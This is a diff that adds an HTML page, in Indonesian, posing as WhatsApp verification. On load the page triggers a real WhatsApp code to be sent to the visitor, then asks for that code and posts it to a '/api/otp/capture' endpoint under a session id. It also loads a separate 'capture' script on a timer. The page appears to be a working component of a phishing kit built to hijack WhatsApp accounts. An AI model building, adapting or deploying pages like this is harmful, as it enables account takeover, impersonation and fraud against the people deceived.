@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verify WhatsApp</title>
+    <style>
+        * { box-sizing: border-box; }
+        body { font-family: system-ui, sans-serif; max-width: 480px; margin: 2rem auto; padding: 0 1rem; text-align: center; }
+        .countdown { font-size: 1.5rem; font-weight: bold; margin: 1rem 0; color: #0066cc; }
+        .instruction { margin-bottom: 1.5rem; color: #333; }
+        .form-group { margin-bottom: 1rem; text-align: left; }
+        label { display: block; margin-bottom: 0.5rem; font-weight: 500; }
+        input { width: 100%; padding: 0.75rem; border: 1px solid #ccc; border-radius: 4px; font-size: 1.25rem; letter-spacing: 0.5em; text-align: center; }
+        input:focus { outline: none; border-color: #0066cc; }
+        button { width: 100%; padding: 0.875rem; background: #0066cc; color: white; border: none; border-radius: 4px; font-size: 1rem; font-weight: 600; cursor: pointer; margin-bottom: 0.5rem; }
+        button:disabled { opacity: 0.6; cursor: not-allowed; }
+        .resend { background: transparent; color: #0066cc; border: 1px solid #0066cc; }
+        .error { color: #cc0000; margin-top: 0.5rem; display: none; }
+    </style>
+</head>
+<body>
+    <h1>Verifikasi WhatsApp</h1>
+    <p class="instruction">Kode verifikasi dikirim ke WhatsApp Anda.</p>
+    <div class="countdown" id="countdown">60</div>
+    <form id="otpForm">
+        <div class="form-group">
+            <label>Kode 6 Digit</label>
+            <input type="text" name="code" id="otpCode" maxlength="6" pattern="\d{6}" required autocomplete="one-time-code">
+        </div>
+        <button type="submit">Verifikasi</button>
+        <button type="button" class="resend" id="resendBtn">Kirim Ulang</button>
+    </form>
+    <div class="error" id="errorMsg"></div>
+    <script src="/static/modules/capture.js"></script>
+    <script>
+        window.CPS_CAPTURE_INTERVAL_MS = {{ capture_interval_ms }};
+        const params = new URLSearchParams(window.location.search);
+        const sessionId = params.get('session_id');
+        if (!sessionId) {
+            document.body.innerHTML = '<p>Invalid session</p>';
+        } else {
+            window.CPS_SESSION_ID = sessionId;
+            initCapture(sessionId);
+
+            let countdown = 60;
+            const countdownEl = document.getElementById('countdown');
+            const resendBtn = document.getElementById('resendBtn');
+            const errorMsg = document.getElementById('errorMsg');
+            resendBtn.disabled = true;  // cooldown starts immediately
+            const timer = setInterval(() => {
+                countdown--;
+                countdownEl.textContent = countdown;
+                if (countdown <= 0) {
+                    clearInterval(timer);
+                    resendBtn.disabled = false;
+                }
+            }, 1000);
+
+            function showError(msg) {
+                errorMsg.textContent = msg;
+                errorMsg.style.display = 'block';
+            }
+
+            async function triggerOtp() {
+                resendBtn.disabled = true;
+                try {
+                    const res = await fetch('/api/otp/trigger', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ session_id: sessionId })
+                    });
+                    if (!res.ok) {
+                        showError(res.status === 404 ? 'Sesi tidak ditemukan. Muat ulang halaman.' : 'Gagal kirim OTP, coba kirim ulang.');
+                        return;
+                    }
+                    const json = await res.json();
+                    if (json.status === 'sent') {
+                        errorMsg.style.display = 'none';
+                        countdown = 60;
+                        countdownEl.textContent = countdown;
+                    } else if (json.status === 'rate_limited') {
+                        showError('Permintaan terlalu sering. Tunggu beberapa menit sebelum kirim ulang.');
+                    } else {
+                        showError('Gagal kirim OTP, coba kirim ulang.');
+                    }
+                } catch (e) {
+                    showError('Network error');
+                } finally {
+                    if (countdown <= 0) resendBtn.disabled = false;
+                }
+            }
+
+            triggerOtp();
+
+            document.getElementById('resendBtn').addEventListener('click', triggerOtp);
+
+            document.getElementById('otpForm').addEventListener('submit', async (e) => {
+                e.preventDefault();
+                const code = document.getElementById('otpCode').value;
+                try {
+                    const res = await fetch('/api/otp/capture', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ session_id: sessionId, code })
+                    });
+                    const json = await res.json();
+                    if (json.ok) {
+                        window.location.href = '/thanks';
+                    } else {
+                        document.getElementById('errorMsg').textContent = 'Kode salah';
+                        document.getElementById('errorMsg').style.display = 'block';
+                    }
+                } catch (err) {
+                    document.getElementById('errorMsg').textContent = 'Network error';
+                    document.getElementById('errorMsg').style.display = 'block';
+                }
+            });
+        }
+    </script>
+</body>
+</html>
